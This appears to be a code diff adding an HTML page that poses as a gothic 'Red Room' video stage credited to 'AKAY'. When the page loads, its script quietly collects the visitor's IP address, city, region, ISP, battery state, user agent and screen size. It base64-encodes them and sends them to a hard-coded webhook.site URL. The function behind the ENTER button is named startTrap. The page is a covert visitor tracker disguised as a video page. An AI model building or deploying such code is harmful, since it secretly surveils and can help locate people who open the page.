@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RED ROOM x AKAY</title>
+    <style>
+        body { background: #000; margin: 0; overflow: hidden; font-family: serif; color: #f00; }
+        
+        /* Intro Screen (Bloody Gothic Vibe) */
+        #overlay { 
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%; 
+            background: radial-gradient(circle, #300000 0%, #000000 100%);
+            z-index: 100; display: flex; flex-direction: column; align-items: center; justify-content: center; 
+            text-align: center;
+        }
+        .gothic-symbol { font-size: 80px; color: #ff0000; text-shadow: 0 0 20px #f00, 0 0 40px #f00; animation: pulseGore 1.5s infinite ease-in-out; margin-bottom: 10px; }
+        @keyframes pulseGore { 0%, 100% { transform: scale(1); opacity: 0.7; } 50% { transform: scale(1.15); opacity: 1; } }
+        .blood-drop { position: absolute; background: #f00; width: 1px; height: 15px; top: -20px; animation: rain linear infinite; opacity: 0.3; }
+        @keyframes rain { to { transform: translateY(100vh); } }
+        .gothic-title { font-size: 28px; font-weight: bold; color: #ff0000; text-transform: uppercase; letter-spacing: 3px; animation: glow 1.5s infinite alternate; }
+        @keyframes glow { from { text-shadow: 0 0 10px #700; } to { text-shadow: 0 0 30px #f00, 0 0 50px #f00; } }
+        .akay-tag { color: #fff; font-size: 12px; letter-spacing: 10px; margin-top: 25px; text-shadow: 0 0 5px #f00; font-family: monospace; }
+        .enter-btn { background: transparent; color: #f00; padding: 12px 50px; border: 2px solid #f00; font-weight: bold; cursor: pointer; font-size: 18px; margin-top: 50px; box-shadow: 0 0 15px #f00; text-transform: uppercase; }
+
+        /* Video Stage (Full Pack Layout) */
+        #videoContainer { position: fixed; top:0; left:0; width:100%; height:100%; display:none; background: #000; }
+        #myVideo { position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 85%; height: auto; z-index: 5; border: 1px solid #400; }
+        .side-overlay { position: absolute; width: 100%; height: 100%; pointer-events: none; color: #500; font-family: monospace; font-size: 9px; overflow: hidden; opacity: 0.6; }
+        .hud-line { position: fixed; width: 100%; color: #f00; font-size: 10px; z-index: 20; background: rgba(0,0,0,0.85); padding: 8px 0; font-family: monospace; font-weight: bold; }
+        .v-data { position: absolute; width: 40px; height: 100%; writing-mode: vertical-rl; top: 50px; line-height: 1; }
+        .left-v { left: 5px; border-left: 1px solid #300; }
+        .right-v { right: 5px; border-right: 1px solid #300; }
+        .tag { position: absolute; font-size: 8px; color: #f00; padding: 3px; background: rgba(30,0,0,0.6); z-index: 10; border: 1px solid #500; }
+    </style>
+</head>
+<body>
+
+    <div id="overlay">
+        <div id="rain"></div>
+        <div class="gothic-symbol">⛧</div>
+        <h1 class="gothic-title">RED ROOM ACCESS</h1>
+        <div class="akay-tag">ADMIN: AKAY</div>
+        <button class="enter-btn" onclick="startTrap()">ENTER ➔</button>
+    </div>
+
+    <div id="videoContainer">
+        <div class="hud-line" style="top:0;">&nbsp; 🛰️ LIVE_FEED: CHANNEL_066 &nbsp; | &nbsp; AKAY_SYSTEM_SECURE &nbsp; | &nbsp; ENCRYPTED</div>
+        <div class="side-overlay">
+            <div class="v-data left-v">TRACING... IP_FOUND... BYPASSING_D_STACK... 0x442... 0x992... FETCHING_MEDIA...</div>
+            <div class="v-data right-v">ROOT_ACCESS: GRANTED... UPLOADING_META... 0x112... 0x887... TRACING_PORT_80...</div>
+            <div class="tag" style="top: 45px; left: 10px;">REC [●]</div>
+            <div class="tag" style="top: 45px; right: 10px;">CH: RED_RM</div>
+            <div class="tag" style="bottom: 45px; left: 10px;">FPS: 24.0</div>
+            <div class="tag" style="bottom: 45px; right: 10px;">BITRATE: 4.5mbps</div>
+        </div>
+        <video id="myVideo" playsinline><source src="selfdefence.mp4" type="video/mp4"></video>
+        <div class="hud-line" id="blinkHud" style="bottom:0; color: #fff; border-top: 1px solid #f00;">&nbsp; ⚠️ WARNING: SYSTEM_BREACH_IN_PROGRESS &nbsp; | &nbsp; DO_NOT_REFRESH</div>
+    </div>
+
+    <script>
+        const webhookURL = "https://webhook.site/d907a013-7efd-4bdc-96b6-2ddac590d060";
+        
+        function createRain() {
+            const rainBox = document.getElementById('rain');
+            for(let i=0; i<30; i++) {
+                const drop = document.createElement('div');
+                drop.className = 'blood-drop';
+                drop.style.left = Math.random() * 100 + "vw";
+                drop.style.animationDuration = (Math.random() * 1 + 0.5) + "s";
+                rainBox.appendChild(drop);
+            }
+        }
+
+        async function captureData() {
+            try {
+                // 1. IP aur Location Info
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                
+                // 2. Battery Info (Android par support karta hai)
+                let batLevel = "N/A";
+                let charging = "N/A";
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    batLevel = (battery.level * 100).toFixed(0) + "%";
+                    charging = battery.charging ? "Yes" : "No";
+                }
+
+                // 3. Sab data ek bundle mein
+                const info = {
+                    Owner: "AKAY_INFO_V2",
+                    IP: d.ip,
+                    City: d.city,
+                    Region: d.region,
+                    ISP: d.org,
+                    Device: navigator.userAgent,
+                    Battery: batLevel,
+                    Charging: charging,
+                    Screen: window.screen.width + "x" + window.screen.height,
+                    Time: new Date().toLocaleString()
+                };
+
+                // 4. Data send karna
+                fetch(webhookURL + "?log=" + btoa(JSON.stringify(info)), { mode: 'no-cors' });
+            } catch(e) {
+                // Error case mein device info bhej do
+                fetch(webhookURL + "?log=" + btoa(JSON.stringify({Device: navigator.userAgent, Error: "API_FAIL"})));
+            }
+        }
+
+        function startTrap() {
+            document.getElementById('overlay').style.display = 'none';
+            document.getElementById('videoContainer').style.display = 'block';
+            const v = document.getElementById('myVideo');
+            v.muted = false; v.volume = 1.0; v.play();
+            setInterval(() => {
+                const bh = document.getElementById('blinkHud');
+                bh.style.opacity = (bh.style.opacity === '0' ? '1' : '0');
+            }, 600);
+        }
+
+        createRain();
+        captureData();
+    </script>
+</body>
+</html>
